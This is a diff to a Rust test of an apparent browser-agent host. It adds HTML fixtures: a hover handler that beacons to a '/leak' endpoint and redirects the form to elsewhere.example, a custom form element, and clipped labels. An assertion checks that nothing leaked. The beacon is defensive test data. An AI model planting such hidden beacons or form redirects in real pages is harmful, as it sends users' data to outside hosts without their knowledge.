@@ -425,10 +425,16 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
         "/frame".into(),
         b"<button>Foreign</button>".to_vec(),
     )]);
+    let (elsewhere, leaked) = serve_site();
+    let long = "x".repeat(101);
+    let clipped = format!("{}…", &long[..99]);
     let html = format!(
         r#"<form method="post">Refundable until one week before arrival<button><span>Save</span></button><button formaction="https://elsewhere.example">Redirect</button></form>
         <form><button><label for="other">Label</label></button></form><button id="other">Other</button>
-        <form><button onmouseenter="this.formAction='https://elsewhere.example'">Hover</button></form>
+        <form><button onmouseenter="navigator.sendBeacon('{elsewhere}/leak'); this.formAction='https://elsewhere.example'">Hover</button></form>
+        <script>customElements.define('x-terms', class extends HTMLElement {{ static formAssociated = true }})</script>
+        <form><x-terms name="refund"></x-terms><button>Custom</button></form>
+        <form><label>{long}<input name="terms"></label><button>Clipped</button></form><form><button aria-label="{long}">Pay</button></form>
         <iframe src="http://127.0.0.1:{other}/frame"></iframe>"#
     );
     let port = super::serve(vec![("/review".into(), html.into_bytes())]);
@@ -463,7 +469,7 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
     let cite = format!("standing:{revision}");
     let caller = host.agent_citing(Some(&cite));
     let (page, _) = host.framed_element(CALLER.into(), id, "Foreign").await;
-    for name in ["Foreign", "Redirect"] {
+    for name in ["Foreign", "Redirect", "Custom", "Clipped", clipped.as_str()] {
         let target = find(&page, "button", name);
         let blocked = host
             .run(caller, "do", id, act(&format!("click {target}")), None)
@@ -512,6 +518,8 @@ async fn standing_click_needs_the_same_citation(engine: &str) {
             assert_eq!(result.unwrap_err().code, "confirm_stale");
         }
     }
+    let leaked = leaked.lock().unwrap().clone();
+    assert!(leaked.is_empty(), "{leaked:?}");
     host.look("close", id, json!({})).await;
 }
 
